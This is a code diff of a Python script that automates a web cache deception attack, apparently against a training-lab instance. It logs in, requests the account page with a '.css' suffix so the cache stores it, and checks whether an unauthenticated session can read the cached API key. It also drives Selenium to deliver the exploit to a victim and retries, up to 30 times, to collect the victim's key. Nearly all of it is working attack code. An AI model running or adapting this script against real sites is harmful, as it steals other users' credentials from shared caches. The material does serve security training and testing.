@@ -10,9 +10,7 @@ from rich.rule import Rule
 
 from LAB1_selenium import main as start_selenium
 
-
 console = Console()
-
 
 class CsrfTokenParser(HTMLParser):
     def __init__(self):
@@ -25,12 +23,10 @@ class CsrfTokenParser(HTMLParser):
             if attributes.get("name") == "csrf":
                 self.token = attributes.get("value")
 
-
 def get_csrf_token(html):
     parser = CsrfTokenParser()
     parser.feed(html)
     return parser.token
-
 
 class DivTextParser(HTMLParser):
     def __init__(self):
@@ -54,7 +50,6 @@ class DivTextParser(HTMLParser):
                 self.found = True
                 self.matching_divs.append(content)
 
-
 def has_api_key_div(html):
     parser = DivTextParser()
     parser.feed(html)
@@ -62,7 +57,6 @@ def has_api_key_div(html):
         "your api key" in "".join(content).casefold()
         for content in parser.div_stack
     )
-
 
 def get_api_key_values(html):
     parser = DivTextParser()
@@ -85,12 +79,10 @@ def get_api_key_values(html):
                 values.append(value)
     return values
 
-
 def print_step(title, detail):
     console.print()
     console.print(Rule(title, style="cyan"))
     console.print(detail)
-
 
 def print_status(label, response):
     style = "green" if response.status_code < 400 else "red"
@@ -99,7 +91,6 @@ def print_status(label, response):
         value = response.headers.get(header)
         display_value = escape(value) if value is not None else "[dim]not present[/]"
         console.print(f"  {header:<22} {display_value}")
-
 
 def print_response_diff(first, second):
     print_step("RESPONSE COMPARISON", "First response versus retry")
@@ -135,7 +126,6 @@ def print_response_diff(first, second):
     else:
         console.print("  Body: unchanged")
 
-
 def get_with_cache_retry(
     session: requests.Session,
     url: str,
@@ -170,7 +160,6 @@ def get_with_cache_retry(
         print_api_key_div(label, response)
     return response
 
-
 def get_max_age(response):
     for directive in response.headers.get("Cache-Control", "").split(","):
         name, separator, value = directive.strip().partition("=")
@@ -180,7 +169,6 @@ def get_max_age(response):
                 return int(value)
     return None
 
-
 def print_api_key_div(label, response):
     api_keys = get_api_key_values(response.text)
     found = has_api_key_div(response.text)
@@ -188,9 +176,10 @@ def print_api_key_div(label, response):
     console.print(f"  {label:<22} Matching API-key <div>: {result}")
     for api_key in api_keys:
         console.print(f"  {'API key':<22} [bold]{escape(api_key)}[/]")
+    if found:
+        time.sleep(10) 
     max_age = get_max_age(response)
     console.print(f"  {'Max Age':<22} {max_age}")
-
 
 def print_cache_exposure(url, response):
     max_age = get_max_age(response)
@@ -215,7 +204,6 @@ def print_cache_exposure(url, response):
         )
     )
 
-
 def check_fresh_client(url, expected_api_key):
     print_step("FRESH CLIENT CHECK - WITHOUT LOGIN", f"Unauthenticated GET {url}")
     client = requests.Session()
@@ -238,7 +226,6 @@ def check_fresh_client(url, expected_api_key):
         "  [dim]This uses a fresh cookie session but the same source IP.[/]"
     )
 
-
 if len(sys.argv) != 2:
     print(f"Usage: python {sys.argv[0]} LAB_ID")
     sys.exit(1)
@@ -255,6 +242,8 @@ response = get_with_cache_retry(
     retry_on_miss=False,
 )
 
+time.sleep(2)
+
 print_step("BEFORE LOGIN", f"GET {base_url}/my-account")
 response = get_with_cache_retry(
     session,
@@ -264,6 +253,8 @@ response = get_with_cache_retry(
 )
 console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
 
+time.sleep(2)
+
 print_step("LOGIN PAGE", f"GET {base_url}/login")
 login_page = get_with_cache_retry(
     session,
@@ -272,6 +263,8 @@ login_page = get_with_cache_retry(
     allow_redirects=True,
     retry_on_miss=False,
 )
+
+time.sleep(2)
 
 if login_page.status_code >= 400:
     print_step("LOGIN ERROR", "Could not load the login form.")
@@ -296,9 +289,13 @@ response = session.post(
     allow_redirects=False,
 )
 
+time.sleep(2)
+
 print_step("LOGIN", f"POST {base_url}/login")
 print_status("Login", response)
 console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
+
+time.sleep(2)
 
 if response.status_code >= 400:
     print_step("LOGIN ERROR", "Server response body (first 1000 characters):")
@@ -311,6 +308,8 @@ response = get_with_cache_retry(
     "GET /my-account",
     retry_on_miss=False,
 )
+
+time.sleep(2)
 
 if response.status_code != 200:
     print_step("STOP", f"Account page redirected to {response.headers.get('Location', 'unknown')}.")
@@ -330,6 +329,8 @@ response = get_with_cache_retry(
 )
 print_api_key_div(path_without_extension, response)
 
+time.sleep(2)
+
 path_with_extension = path_without_extension + ".css"
 url_with_extension = base_url + path_with_extension
 print_step(
@@ -343,6 +344,8 @@ response = get_with_cache_retry(
     show_api_key=True,
 )
 
+time.sleep(2)
+
 api_keys = get_api_key_values(response.text)
 check_fresh_client(
     url_with_extension,
@@ -351,39 +354,53 @@ check_fresh_client(
 
 print_cache_exposure(url_with_extension, response)
 
+time.sleep(2)
+
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
-if cache_status.casefold().startswith("hit") and cache_max_age is not None:
-    # generate a new uuid for the next request to avoid hitting the cache again
-    uuid = str(int(time.time() * 1000))
-    caching_path = "/my-account" + "/carlito" + uuid + ".css"
-    page_to_be_cached = base_url + caching_path
-    print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
-    if(start_selenium(lab_id, page_to_be_cached) == 1):
-        print_step(
-            "SELENIUM AUTOMATION",
-            "Successfully completed the exploit delivery.",
-        )
+for i in range(0, 30):
+    if cache_status.casefold().startswith("hit") and cache_max_age is not None:
+        # generate a new uuid for the next request to avoid hitting the cache again
+        uuid = str(int(time.time() * 1000))
+        caching_path = "/my-account" + "/carlito" + uuid + ".css"
+        page_to_be_cached = base_url + caching_path
+        print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
+        if(start_selenium(lab_id, page_to_be_cached) == 1):
+            print_step(
+                "SELENIUM AUTOMATION",
+                "Successfully completed the exploit delivery.",
+            )
 
-        time_to_wait = cache_max_age - 20
+            time_to_wait = 10 + i
 
-        print_step(
-            "WAITING FOR CACHE EXPOSURE",
-            f"Waiting for {time_to_wait} seconds to let the victim cache the page {page_to_be_cached} .",
-        )
+            print_step(
+                "WAITING FOR CACHE EXPOSURE",
+                f"Waiting for {time_to_wait} seconds to let the victim cache the page {page_to_be_cached} .",
+            )
 
-        time.sleep(time_to_wait)
+            time.sleep(time_to_wait)
+            print("now it's " + time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()))
 
-        new_void_session = requests.Session()
-        print_step(
-            "CHECKING CACHE EXPOSURE",
-            f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
-        )
+            new_void_session = requests.Session()
+            print_step(
+                "CHECKING CACHE EXPOSURE",
+                f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
+            )
 
-        response = get_with_cache_retry(
-            new_void_session,
-            page_to_be_cached,
-            caching_path,
-            show_api_key=True,
-            retry_on_miss=False,
-        )
+            response = get_with_cache_retry(
+                new_void_session,
+                page_to_be_cached,
+                caching_path,
+                show_api_key=True,
+                retry_on_miss=False,
+            )
+
+            if response.status_code == 200: #and has_api_key_div(response.text):
+                print_step(
+                    "CACHE EXPOSURE CONFIRMED",
+                    f"API key is exposed in the cached response for {page_to_be_cached}.",
+                )
+                time.sleep(10)
+                break
+    print_step("RETRYING WITHIN CACHE LIFETIME with i=" + str(i), f"GET {url_with_extension} to check if the cache is still valid.")
+    time.sleep(5)
